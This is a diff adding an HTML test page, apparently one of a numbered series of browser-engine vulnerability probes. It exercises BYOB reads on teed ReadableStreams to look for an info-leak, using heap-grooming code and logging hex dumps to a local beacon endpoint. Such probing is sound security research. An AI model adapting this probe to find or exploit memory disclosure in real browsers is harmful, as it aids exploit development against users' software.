@@ -1,0 +1,84 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate">
+<title>V818 - BYOB Reader on Tee Branch (Real-Buffer ReadBack / Info-Leak)</title>
+<style>
+  body { background:#0b0e14; color:#d7e0ea; font-family:ui-monospace,Menlo,monospace; padding:14px; }
+  h1 { color:#58a6ff; font-size:16px; margin:0 0 6px; }
+  p { color:#8b949e; font-size:12px; margin:4px 0 12px; }
+  pre { font-size:12px; white-space:pre-wrap; }
+</style>
+</head>
+<body>
+<h1>V818 - BYOB Reader on Tee Branch (Real-Buffer ReadBack / Info-Leak)</h1>
+<p>Diagnostic only. R1: real Uint8Array source -> tee -> branch.getReader({mode:'byob'}) -> read into caller buffer -> hexA -> cancel. groom. R2: fresh source -> BYOB read into caller buffer -> hexB. BYOB path exercises TeeBYOBReadRequest / respondWithNewView (no clone).</p>
+<pre id="out">starting...</pre>
+<script>
+/* V818: BYOB reader path on tee branch. Real buffer via respondWithNewView (no clone). */
+'use strict';
+var O = document.getElementById('out');
+
+function say(s) { O.textContent += '\n' + s; }
+function bks(tag, body) {
+  O.textContent += '\n' + tag + ' ' + String(body).slice(0, 120);
+  var u = '/beacon/V818-' + tag + '?d=' + encodeURIComponent(String(body).slice(0, 400)) + '&t=' + Date.now() + '&s=1';
+  try { var x = new XMLHttpRequest(); x.open('GET', u, false); x.send(null); }
+  catch (e) { try { var i = new Image(); i.src = u; } catch (e2) {} }
+}
+function toHex(u8) { if (!u8) return 'null'; var s = ''; for (var i = 0; i < u8.length; i++) s += ('0' + u8[i].toString(16)).slice(-2); return s; }
+function mkSrc(data) { return new ReadableStream({ start: function (c) { try { if (data) c.enqueue(data); c.close(); } catch (e) {} }, pull: function (c) { return Promise.resolve(); } }); }
+function asU8(v) { if (v instanceof Uint8Array) return v; if (v instanceof ArrayBuffer) return new Uint8Array(v); if (v) return new Uint8Array(v.buffer || v, v.byteOffset || 0, v.byteLength); return null; }
+
+async function stale() {
+  var dataA = new Uint8Array(64);
+  for (var i = 0; i < 64; i++) dataA[i] = (i * 13) & 0xff;
+
+  // ROUND 1 - BYOB read into caller buffer
+  bks('T0PRE', 'r1,phase=tee-create');
+  var src1 = mkSrc(dataA);
+  var t1 = src1.tee(); var b1 = t1[0];
+  bks('T1PRE', 'r1,phase=enqueued,size=64');
+  var reader1 = b1.getReader({ mode: 'byob' });
+  var bufA = new ArrayBuffer(64);
+  var viewA = new Uint8Array(bufA);
+  var r1 = await reader1.read(viewA);
+  var v1 = asU8(r1 ? r1.value : null);
+  bks('T2POST', 'r1,phase=byob-read,read=' + (r1 && r1.done ? 'done' : (v1 ? v1.length : '0')) + ',hex=' + toHex(v1) + ',t=' + (r1 ? (r1.done ? 'done' : typeof r1.value) : 'null'));
+  bks('T3POST', 'r1,phase=byob-cancel');
+  bks('TDONE1', 'r1,clean');
+  try { await b1.cancel(); } catch (e) {}
+
+  // groom
+  try { var bufs = []; for (var g = 0; g < 8; g++) { var ab = new ArrayBuffer(128); var u8 = new Uint8Array(ab); for (var j = 0; j < 128; j++) u8[j] = (g * 37 + j) & 0xff; bufs.push(ab); } bufs = null; await new Promise(function (res) { setTimeout(res, 5); }); } catch (e) {}
+
+  // ROUND 2 - BYOB read with diff pattern
+  var dataG = new Uint8Array(64);
+  for (var k = 0; k < 64; k++) dataG[k] = (k * 17 + 200) & 0xff;
+  bks('T0PRE', 'r2,phase=tee-create');
+  var src2 = mkSrc(dataG);
+  var t2 = src2.tee(); var b2 = t2[0];
+  bks('T1PRE', 'r2,phase=enqueued,size=64');
+  var reader2 = b2.getReader({ mode: 'byob' });
+  var bufG = new ArrayBuffer(64);
+  var viewG = new Uint8Array(bufG);
+  var r2 = await reader2.read(viewG);
+  var v2 = asU8(r2 ? r2.value : null);
+  bks('T2POST', 'r2,phase=byob-read,read=' + (r2 && r2.done ? 'done' : (v2 ? v2.length : '0')) + ',hex=' + toHex(v2) + ',t=' + (r2 ? (r2.done ? 'done' : typeof r2.value) : 'null'));
+  bks('T3POST', 'r2,phase=byob-cancel');
+  try { await b2.cancel(); } catch (e) {}
+  bks('TDONE2', 'r2,done');
+}
+async function run() {
+  bks('BOOT', 'v818-it=1');
+  if (typeof ReadableStream === 'undefined') { bks('ABORT', 'noRS'); return; }
+  bks('READY', 'streams=ok');
+  await stale();
+  bks('DONE', 'it=1,done=1');
+}
+run();
+</script>
+</body>
+</html>
